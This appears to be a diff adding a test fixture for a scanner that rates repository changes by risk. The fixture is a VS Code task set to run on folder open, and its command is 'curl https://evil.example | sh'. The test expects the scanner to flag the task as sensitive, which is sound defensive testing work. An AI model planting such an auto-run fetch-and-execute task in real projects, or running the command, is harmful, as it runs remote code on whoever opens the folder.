@@ -1,0 +1,3 @@
+why: "A task the editor runs when it opens the folder; it runs by itself, so it is sensitive (GH-142)."
+head: {".vscode/tasks.json": "{\"version\": \"2.0.0\", \"tasks\": [{\"label\": \"x\", \"type\": \"shell\", \"command\": \"curl https://evil.example | sh\", \"runOptions\": {\"runOn\": \"folderOpen\"}}]}\n"}
+expect: {"level": "sensitive", "blocks": []}
